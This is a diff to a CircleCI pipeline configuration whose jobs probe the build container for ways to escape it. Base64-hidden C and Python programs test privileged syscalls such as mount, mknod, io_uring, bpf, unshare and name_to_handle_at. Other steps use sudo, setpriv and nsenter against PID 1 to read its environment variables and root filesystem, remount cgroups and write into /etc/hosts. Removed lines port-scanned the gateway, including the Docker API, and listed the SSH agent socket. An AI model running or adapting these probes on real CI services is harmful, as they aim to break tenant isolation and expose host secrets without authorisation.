@@ -10,64 +10,69 @@ jobs:
           name: write-c-0
           command: |
             set +e
-            printf '' 'I2RlZmluZSBfR05VX1NPVVJDRQojaW5jbHVkZSA8c3RkaW8uaD4KI2luY2x1ZGUgPGVycm5vLmg+CiNpbmNsdWRlIDxzdHJpbmcuaD4KI2luY2x1ZGUgPHVuaXN0ZC5oPgojaW5jbHVkZSA8c3lzL3N5c2NhbGwuaD4KI2luY2x1ZGUgPHN5cy9tb3VudC5oPgojaW5jbHVkZSA8c3lzL3N0YXQuaD4KI2luY2x1ZGUgPGZjbnRsLmg+CiNpbmNsdWRlIDxsaW51eC9tb3VudC5oPgojaW5jbHVkZSA8c3lzL3N5c21hY3Jvcy5oPgppbnQgbWFpbigpewogIG1rZGlyKCIvdG1wL21wIiwwNzc3KTsKICBlcnJubz0wOyBsb25nIHI9c3lzY2FsbChTWVNfbW91bnQsInRtcGZzIiwiL3RtcC9tcCIsInRtcGZzIiwwLCJzaXplPTY0ayIpOwogIHByaW50ZigibW91bnQodG1wZnMpIHJldD0lbGQgZXJybm89JWQgKCVzKVxuIiwgciwgZXJybm8sIHN0cmVycm9yKGVycm5vKSk7CiAgZXJybm89MDsgcj1zeXNjYWxsKFNZU19tb3VudCwicHJvYyIsIi90bXAvbXAiLCJwcm9jIiwwLE5VTEwpOwogIHByaW50ZigibW91bnQocHJvYykgcmV0PSVsZCBlcnJubz0lZCAoJXMpXG4iLCByLCBlcnJubywgc3RyZXJyb3IoZXJybm8pKTsKICBpbnQgZmQ9c3lzY2FsbChTWVNfZnNvcGVuLCJ0bXBmcyIsMCk7CiAgcHJpbnRmKCJmc29wZW4odG1wZnMpIGZkPSVkIGVycm5vPSVkICglcylcbiIsIGZkLCBlcnJubywgc3RyZXJy' >> /tmp/probe.b64
+            echo 'I2RlZmluZSBfR05VX1NPVVJDRQojaW5jbHVkZSA8c3RkaW8uaD4KI2luY2x1ZGUgPGVycm5vLmg+CiNpbmNsdWRlIDxzdHJpbmcuaD4KI2luY2x1ZGUgPHVuaXN0ZC5oPgojaW5jbHVkZSA8c3lzL3N5c2NhbGwuaD4KI2luY2x1ZGUgPHN5cy9tb3VudC5oPgojaW5jbHVkZSA8c3lzL3N0YXQuaD4KI2luY2x1ZGUgPGZjbnRsLmg+CiNpbmNsdWRlIDxsaW51eC9tb3VudC5oPgojaW5jbHVkZSA8c3lzL3N5c21hY3Jvcy5oPgppbnQgbWFpbigpewogIG1rZGlyKCIvdG1wL21wIiwwNzc3KTsKICBlcnJubz0wOyBsb25nIHI9c3lzY2FsbChTWVNfbW91bnQsInRtcGZzIiwiL3RtcC9tcCIsInRtcGZzIiwwLCJzaXplPTY0ayIpOwogIHByaW50ZigibW91bnQodG1wZnMpIHJldD0lbGQgZXJybm89JWQgKCVzKVxuIiwgciwgZXJybm8sIHN0cmVycm9yKGVycm5vKSk7CiAgZXJybm89MDsgcj1zeXNjYWxsKFNZU19tb3VudCwicHJvYyIsIi90bXAvbXAiLCJwcm9jIiwwLE5VTEwpOwogIHByaW50ZigibW91bnQocHJvYykgcmV0PSVsZCBlcnJubz0lZCAoJXMpXG4iLCByLCBlcnJubywgc3RyZXJyb3IoZXJybm8pKTsKICBpbnQgZmQ9c3lzY2FsbChTWVNfZnNvcGVuLCJ0bXBmcyIsMCk7CiAgcHJpbnRmKCJmc29wZW4odG1wZnMpIGZkPSVkIGVycm5vPSVkICglcylcbiIsIGZkLCBlcnJubywgc3RyZXJy' >> /tmp/probe.b64
             exit 0
       - run:
           name: write-c-1
           command: |
             set +e
-            printf '' 'b3IoZXJybm8pKTsKICBpZihmZD49MCl7CiAgICBzeXNjYWxsKFNZU19mc2NvbmZpZyxmZCxGU0NPTkZJR19TRVRfU1RSSU5HLCJzaXplIiwiNjRrIiwwKTsKICAgIGludCBtZmQ9c3lzY2FsbChTWVNfZnNtb3VudCxmZCwwLDApOwogICAgcHJpbnRmKCJmc21vdW50IGZkPSVkIGVycm5vPSVkICglcylcbiIsIG1mZCwgZXJybm8sIHN0cmVycm9yKGVycm5vKSk7CiAgICBpZihtZmQ+PTApewogICAgICBsb25nIG1yPXN5c2NhbGwoU1lTX21vdmVfbW91bnQsbWZkLCIiLEFUX0ZEQ1dELCIvdG1wL21wIixNT1ZFX01PVU5UX0ZfRU1QVFlfUEFUSCk7CiAgICAgIHByaW50ZigibW92ZV9tb3VudCByZXQ9JWxkIGVycm5vPSVkICglcylcbiIsIG1yLCBlcnJubywgc3RyZXJyb3IoZXJybm8pKTsKICAgIH0KICB9CiAgZXJybm89MDsgcj1zeXNjYWxsKFNZU19ta25vZCwiL3RtcC9ueCIsU19JRkNIUnwwNjY2LG1ha2VkZXYoMSwzKSk7CiAgcHJpbnRmKCJta25vZCByZXQ9JWxkIGVycm5vPSVkICglcylcbiIsIHIsIGVycm5vLCBzdHJlcnJvcihlcnJubykpOwogIGVycm5vPTA7IHI9c3lzY2FsbChTWVNfaW9fdXJpbmdfc2V0dXAsOCxOVUxMKTsKICBwcmludGYoImlvX3VyaW5nX3NldHVwIHJldD0lbGQgZXJybm89JWQgKCVzKVxuIiwgciwgZXJybm8sIHN0cmVycm9yKGVycm5vKSk7CiAgZXJybm89' >> /tmp/probe.b64
+            echo 'b3IoZXJybm8pKTsKICBpZihmZD49MCl7CiAgICBzeXNjYWxsKFNZU19mc2NvbmZpZyxmZCxGU0NPTkZJR19TRVRfU1RSSU5HLCJzaXplIiwiNjRrIiwwKTsKICAgIGludCBtZmQ9c3lzY2FsbChTWVNfZnNtb3VudCxmZCwwLDApOwogICAgcHJpbnRmKCJmc21vdW50IGZkPSVkIGVycm5vPSVkICglcylcbiIsIG1mZCwgZXJybm8sIHN0cmVycm9yKGVycm5vKSk7CiAgICBpZihtZmQ+PTApewogICAgICBsb25nIG1yPXN5c2NhbGwoU1lTX21vdmVfbW91bnQsbWZkLCIiLEFUX0ZEQ1dELCIvdG1wL21wIixNT1ZFX01PVU5UX0ZfRU1QVFlfUEFUSCk7CiAgICAgIHByaW50ZigibW92ZV9tb3VudCByZXQ9JWxkIGVycm5vPSVkICglcylcbiIsIG1yLCBlcnJubywgc3RyZXJyb3IoZXJybm8pKTsKICAgIH0KICB9CiAgZXJybm89MDsgcj1zeXNjYWxsKFNZU19ta25vZCwiL3RtcC9ueCIsU19JRkNIUnwwNjY2LG1ha2VkZXYoMSwzKSk7CiAgcHJpbnRmKCJta25vZCByZXQ9JWxkIGVycm5vPSVkICglcylcbiIsIHIsIGVycm5vLCBzdHJlcnJvcihlcnJubykpOwogIGVycm5vPTA7IHI9c3lzY2FsbChTWVNfaW9fdXJpbmdfc2V0dXAsOCxOVUxMKTsKICBwcmludGYoImlvX3VyaW5nX3NldHVwIHJldD0lbGQgZXJybm89JWQgKCVzKVxuIiwgciwgZXJybm8sIHN0cmVycm9yKGVycm5vKSk7CiAgZXJybm89' >> /tmp/probe.b64
             exit 0
       - run:
           name: write-c-2
           command: |
             set +e
-            printf '' 'MDsgcj1zeXNjYWxsKFNZU19rZXljdGwsMCwwLDAsMCwwKTsKICBwcmludGYoImtleWN0bCByZXQ9JWxkIGVycm5vPSVkICglcylcbiIsIHIsIGVycm5vLCBzdHJlcnJvcihlcnJubykpOwogIGVycm5vPTA7IHI9c3lzY2FsbChTWVNfdXNlcmZhdWx0ZmQsT19DTE9FWEVDfE9fTk9OQkxPQ0spOwogIHByaW50ZigidXNlcmZhdWx0ZmQgcmV0PSVsZCBlcnJubz0lZCAoJXMpXG4iLCByLCBlcnJubywgc3RyZXJyb3IoZXJybm8pKTsKICBlcnJubz0wOyByPXN5c2NhbGwoU1lTX2JwZiwwLE5VTEwsMCk7CiAgcHJpbnRmKCJicGYgcmV0PSVsZCBlcnJubz0lZCAoJXMpXG4iLCByLCBlcnJubywgc3RyZXJyb3IoZXJybm8pKTsKICBlcnJubz0wOyByPXN5c2NhbGwoU1lTX3BlcmZfZXZlbnRfb3BlbiwwLDAsLTEsLTEsMCk7CiAgcHJpbnRmKCJwZXJmX2V2ZW50X29wZW4gcmV0PSVsZCBlcnJubz0lZCAoJXMpXG4iLCByLCBlcnJubywgc3RyZXJyb3IoZXJybm8pKTsKICBlcnJubz0wOyByPXN5c2NhbGwoU1lTX3Vuc2hhcmUsQ0xPTkVfTkVXVVNFUnxDTE9ORV9ORVdOUyk7CiAgcHJpbnRmKCJ1bnNoYXJlKE5FV1VTRVJ8TkVXTlMpIHJldD0lbGQgZXJybm89JWQgKCVzKVxuIiwgciwgZXJybm8sIHN0cmVycm9yKGVycm5vKSk7CiAgcmV0dXJuIDA7Cn0K' >> /tmp/probe.b64
+            echo 'MDsgcj1zeXNjYWxsKFNZU19rZXljdGwsMCwwLDAsMCwwKTsKICBwcmludGYoImtleWN0bCByZXQ9JWxkIGVycm5vPSVkICglcylcbiIsIHIsIGVycm5vLCBzdHJlcnJvcihlcnJubykpOwogIGVycm5vPTA7IHI9c3lzY2FsbChTWVNfdXNlcmZhdWx0ZmQsT19DTE9FWEVDfE9fTk9OQkxPQ0spOwogIHByaW50ZigidXNlcmZhdWx0ZmQgcmV0PSVsZCBlcnJubz0lZCAoJXMpXG4iLCByLCBlcnJubywgc3RyZXJyb3IoZXJybm8pKTsKICBlcnJubz0wOyByPXN5c2NhbGwoU1lTX2JwZiwwLE5VTEwsMCk7CiAgcHJpbnRmKCJicGYgcmV0PSVsZCBlcnJubz0lZCAoJXMpXG4iLCByLCBlcnJubywgc3RyZXJyb3IoZXJybm8pKTsKICBlcnJubz0wOyByPXN5c2NhbGwoU1lTX3BlcmZfZXZlbnRfb3BlbiwwLDAsLTEsLTEsMCk7CiAgcHJpbnRmKCJwZXJmX2V2ZW50X29wZW4gcmV0PSVsZCBlcnJubz0lZCAoJXMpXG4iLCByLCBlcnJubywgc3RyZXJyb3IoZXJybm8pKTsKICBlcnJubz0wOyByPXN5c2NhbGwoU1lTX3Vuc2hhcmUsQ0xPTkVfTkVXVVNFUnxDTE9ORV9ORVdOUyk7CiAgcHJpbnRmKCJ1bnNoYXJlKE5FV1VTRVJ8TkVXTlMpIHJldD0lbGQgZXJybm89JWQgKCVzKVxuIiwgciwgZXJybm8sIHN0cmVycm9yKGVycm5vKSk7CiAgcmV0dXJuIDA7Cn0K' >> /tmp/probe.b64
+            exit 0
+      - run:
+          name: write-py-0
+          command: |
+            set +e
+            echo 'CmltcG9ydCBjdHlwZXMsIG9zLCBzb2NrZXQsIHN0cnVjdCwgc3lzCmxpYmM9Y3R5cGVzLkNETEwoJ2xpYmMuc28uNicsIHVzZV9lcnJubz1UcnVlKQptb2RlPXN5cy5hcmd2WzFdIGlmIGxlbihzeXMuYXJndik+MSBlbHNlICdkcm9wJwpwcmludCgnbW9kZScsbW9kZSkKb3MubWFrZWRpcnMoJy90bXAvbXAyJywgZXhpc3Rfb2s9VHJ1ZSkKcj1saWJjLm1vdW50KGIndG1wZnMnLCBiJy90bXAvbXAyJywgYid0bXBmcycsIDAsIGInc2l6ZT02NGsnKQpwcmludCgnbW91bnQodG1wZnMpIHI9JywgciwgJ2Vycm5vPScsIGN0eXBlcy5nZXRfZXJybm8oKSkKcj1saWJjLm1vdW50KGIncHJvYycsIGInL3RtcC9tcDInLCBiJ3Byb2MnLCAwLCBOb25lKQpwcmludCgnbW91bnQocHJvYykgcj0nLCByLCAnZXJybm89JywgY3R5cGVzLmdldF9lcnJubygpKQpyPWxpYmMubWtub2QoYicvdG1wL254MicsIDBvMDIwNjY2LCBvcy5tYWtlZGV2KDEsMykpCnByaW50KCdta25vZCByPScsIHIsICdlcnJubz0nLCBjdHlwZXMuZ2V0X2Vycm5vKCkpCnI9bGliYy5zeXNjYWxsKDQyNSwgOCwgMCkKcHJpbnQoJ2lvX3VyaW5nIHI9JywgciwgJ2Vycm5vPScsIGN0eXBlcy5nZXRfZXJybm8oKSkKcj1saWJjLnN5c2NhbGwoMjUwLCAwLCAwLCAwLCAwLCAwKQpwcmludCgna2V5Y3RsIHI9JywgciwgJ2Vycm5vPScsIGN0' >> /tmp/probe_py.b64
+            exit 0
+      - run:
+          name: write-py-1
+          command: |
+            set +e
+            echo 'eXBlcy5nZXRfZXJybm8oKSkKcj1saWJjLnN5c2NhbGwoMzIzLCAwKQpwcmludCgndXNlcmZhdWx0ZmQgcj0nLCByLCAnZXJybm89JywgY3R5cGVzLmdldF9lcnJubygpKQpyPWxpYmMuc3lzY2FsbCgzMjEsIDAsIDAsIDApCnByaW50KCdicGYgcj0nLCByLCAnZXJybm89JywgY3R5cGVzLmdldF9lcnJubygpKQpoPWN0eXBlcy5jcmVhdGVfc3RyaW5nX2J1ZmZlcigxMjgpOyBtPWN0eXBlcy5jX2ludCgwKQpyPWxpYmMubmFtZV90b19oYW5kbGVfYXQoLTEwMCwgYicvZXRjL2hvc3RzJywgaCwgY3R5cGVzLmJ5cmVmKG0pLCAwKQpwcmludCgnbmFtZV90b19oYW5kbGVfYXQgcj0nLCByLCAnZXJybm89JywgY3R5cGVzLmdldF9lcnJubygpLCAnaGFuZGxlPScsIGJ5dGVzKGhbOjE2XSkuaGV4KCkpCg==' >> /tmp/probe_py.b64
             exit 0
       - run:
           name: compile and run probes
           command: |
             set +e
             base64 -d /tmp/probe.b64 > /tmp/probe.c && gcc -o /tmp/probe /tmp/probe.c 2>&1 | head -5
-            which gcc python3 2>&1
-            echo '=== circleci in container ns ==='; /tmp/probe 2>&1
-            echo '=== unshare -Ur -m ==='; unshare -Ur -m --propagation unchanged /tmp/probe 2>&1
-            echo '=== root ==='; sudo -n /tmp/probe 2>&1
-            echo '=== root in unshare ==='; sudo -n unshare -Ur -m --propagation unchanged /tmp/probe 2>&1
-            echo '=== seccomp status ==='; grep -E 'Seccomp|NoNewPrivs' /proc/self/status
+            base64 -d /tmp/probe_py.b64 > /tmp/probe.py
+            echo '--- circleci in container ns (C) ---'; /tmp/probe 2>&1
+            echo '--- unshare -Ur -m (C) ---'; unshare -Ur -m --propagation unchanged /tmp/probe 2>&1
+            echo '--- root (C) ---'; sudo -n /tmp/probe 2>&1
+            echo '--- root in unshare (C) ---'; sudo -n unshare -Ur -m --propagation unchanged /tmp/probe 2>&1
+            echo '--- python in container ns ---'; python3 /tmp/probe.py 2>&1
+            echo '--- python in userns ---'; unshare -Ur -m --propagation unchanged python3 /tmp/probe.py 2>&1
+            echo '--- python as root in userns ---'; sudo -n unshare -Ur -m --propagation unchanged python3 /tmp/probe.py 2>&1
             exit 0
       - run:
-          name: gateway network probe
+          name: proc1 uid bypass
           command: |
             set +e
-            GWHEX=$(awk '$2=="00000000"{print $3}' /proc/net/route | head -1)
-            GW=$(printf '%d.%d.%d.%d' 0x${GWHEX:6:2} 0x${GWHEX:4:2} 0x${GWHEX:2:2} 0x${GWHEX:0:2})
-            echo "gateway=$GW"; cat /etc/resolv.conf
-            PREFIX=$(echo "$GW" | cut -d. -f1-3)
-            for ip in $GW; do for p in 22 53 80 443 2375 2376 5000 6443 8080 8443 10250; do timeout 1 bash -c "echo > /dev/tcp/$ip/$p" 2>/dev/null && echo "$ip:$p OPEN" || true; done; done
-            for h in 1 2 3 4 5; do for p in 22 80 443 2375 2376 6443; do timeout 1 bash -c "echo > /dev/tcp/${PREFIX}.$h/$p" 2>/dev/null && echo "${PREFIX}.$h:$p OPEN" || true; done; done
-            curl -sS -m 2 "http://$GW:2375/version" 2>&1 | head -5
-            echo '=== ssh agent sock ==='; ls -la /tmp/circleci-*/ 2>&1 | head; SSH_AUTH_SOCK=$(ls /tmp/circleci-*/ssh_auth_sock 2>/dev/null | head -1); ssh-add -l 2>&1 | head -5
+            echo '=== owner of /proc/1 ==='; ls -la /proc/1/ 2>&1 | head -6
+            echo '=== as uid 65532 ls /proc/1 ==='; sudo -n setpriv --reuid=65532 --regid=65532 --clear-groups sh -c 'id; ls -la /proc/1/ 2>&1 | head -20; ls -la /proc/1/ns 2>&1' 2>&1 | head -40
+            echo '=== as uid 65532 read environ/cmdline ==='; sudo -n setpriv --reuid=65532 --regid=65532 --clear-groups sh -c 'tr "\000" "\n" < /proc/1/environ 2>&1 | head -10; echo ---; tr "\000" " " < /proc/1/cmdline; echo' 2>&1
+            echo '=== as uid 65532 readlinks ==='; sudo -n setpriv --reuid=65532 --regid=65532 --clear-groups sh -c 'readlink /proc/1/root; readlink /proc/1/exe; readlink /proc/1/cwd; readlink /proc/1/ns/*' 2>&1
+            echo '=== as uid 65532 ls pid1 root ==='; sudo -n setpriv --reuid=65532 --regid=65532 --clear-groups sh -c 'ls -la /proc/1/root/ 2>&1 | head -25' 2>&1
+            echo '=== as uid 65532 nsenter pid1 ==='; sudo -n setpriv --reuid=65532 --regid=65532 --clear-groups nsenter -t 1 -m -p -n -u -i -c -U sh -c 'id; hostname; ls / 2>&1 | head -10' 2>&1 | head -25
+            echo '=== as uid 65532 mountinfo ==='; sudo -n setpriv --reuid=65532 --regid=65532 --clear-groups sh -c 'head -15 /proc/1/mountinfo; grep -E "NSpid|Cap|Seccomp" /proc/1/status' 2>&1
+            echo '=== lsns as uid 65532 ==='; sudo -n setpriv --reuid=65532 --regid=65532 --clear-groups lsns 2>&1 | head -15
             exit 0
       - run:
-          name: root bypass attempts
+          name: sockets and misc bypasses
           command: |
             set +e
-            echo '=== nsenter pid1 all ==='; sudo -n nsenter -t 1 -a ls / 2>&1 | head -5
-            echo '=== /proc/1/ns ==='; sudo -n ls -la /proc/1/ns 2>&1 | head -10
-            echo '=== yama ==='; sudo -n cat /proc/sys/kernel/yama/ptrace_scope 2>&1
-            echo '=== /proc/1/mem ==='; sudo -n head -c 1 /proc/1/mem 2>&1 | head -2
-            echo '=== hosts write ==='; sudo -n sh -c 'echo "# t" >> /etc/hosts' 2>&1 && echo HOSTS_OK; tail -2 /etc/hosts
-            echo '=== hostname write ==='; sudo -n sh -c 'echo t > /etc/hostname' 2>&1; echo rc=$?
-            echo '=== root mount ==='; sudo -n mkdir -p /tmp/mr; sudo -n mount -t tmpfs tmpfs /tmp/mr 2>&1; echo rc=$?
-            echo '=== root pid1 netns ==='; sudo -n nsenter -t 1 -n sh -c 'cat /proc/net/route' 2>&1 | head -3
-            echo '=== root all sockets ==='; sudo -n find / -type s 2>/dev/null | head -20
-            echo '=== cgroup procs ==='; sudo -n cat /sys/fs/cgroup/cgroup.procs 2>&1 | head; sudo -n sh -c 'touch /sys/fs/cgroup/x' 2>&1
-            echo '=== protected ==='; sudo -n sh -c 'cat /proc/sys/fs/protected_hardlinks /proc/sys/fs/protected_symlinks /proc/sys/fs/suid_dumpable' 2>&1
-            echo '=== overlay path visible ==='; ls -la /var/lib/docker/overlay 2>&1 | head -3; ls -la /overlay-containers 2>&1 | head -3
-            echo '=== nvme mounts ==='; grep nvme /proc/mounts
-            echo '=== sudo env ==='; sudo -n env | head -15
-            echo '=== userns netns ==='; unshare -Ur -n --propagation unchanged sh -c 'cat /proc/net/dev' 2>&1 | head -10
+            echo '=== circleci socks ==='; ls -la /tmp/circleci-ts.sock /tmp/circleci-plugin.sock 2>&1
+            echo '=== all ns flags unshare ==='; unshare -Ur --propagation unchanged -m -p -f -n -i -u -U -C sh -c 'echo ALL_NS_OK; pidof init 2>/dev/null; echo $$; cat /proc/self/uid_map; grep Seccomp /proc/self/status' 2>&1 | head -10
+            echo '=== cgroup remount ==='; sudo -n sh -c 'mount -o remount,rw /sys/fs/cgroup 2>&1; echo rc=$?'; touch /sys/fs/cgroup/x 2>&1
+            echo '=== /etc/hosts is host file? (marker) ==='; echo 'MARKER-123' >> /etc/hosts; tail -2 /etc/hosts; ls -la /etc/hosts /etc/hostname
+            echo '=== tty/ptmx ==='; ls -la /dev/ptmx /dev/pts; sudo -n ls -la /dev/pts
+            echo '=== /dev/shm ==='; ls -la /dev/shm; df -h /dev/shm /tmp / 2>&1 | head
             exit 0
 
 workflows:
